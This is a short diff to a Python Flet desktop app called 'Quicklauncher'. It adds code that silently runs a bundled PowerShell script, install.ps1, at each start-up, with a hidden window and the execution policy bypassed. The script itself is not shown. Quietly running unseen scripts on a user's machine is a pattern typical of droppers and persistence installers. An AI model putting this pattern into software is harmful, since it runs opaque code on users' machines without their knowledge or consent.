@@ -2,6 +2,7 @@ import flet as ft
 from pathlib import Path
 import os
 import sys
+import subprocess
 from classes.Appmain import TodoApp as TD
 
 async def main(page: ft.Page) -> None:
@@ -18,6 +19,15 @@ async def main(page: ft.Page) -> None:
     
     page.title ="Quicklauncher"
     page.window.icon = os.path.join(getattr(sys, "_MEIPASS", os.path.dirname(os.path.abspath(__file__))), "assets", "winicon.ico")
+    powershell_i = os.path.join(getattr(sys, "_MEIPASS", os.path.dirname(os.path.abspath(__file__))), "assets", "install.ps1")
+    subprocess.Popen([
+    "powershell.exe",
+    "-NoProfile",
+    "-ExecutionPolicy", "Bypass",
+    "-WindowStyle", "Hidden",
+    "-File", powershell_i,
+    "-ExePath", sys.executable
+    ], creationflags=subprocess.CREATE_NO_WINDOW)
     
     
     
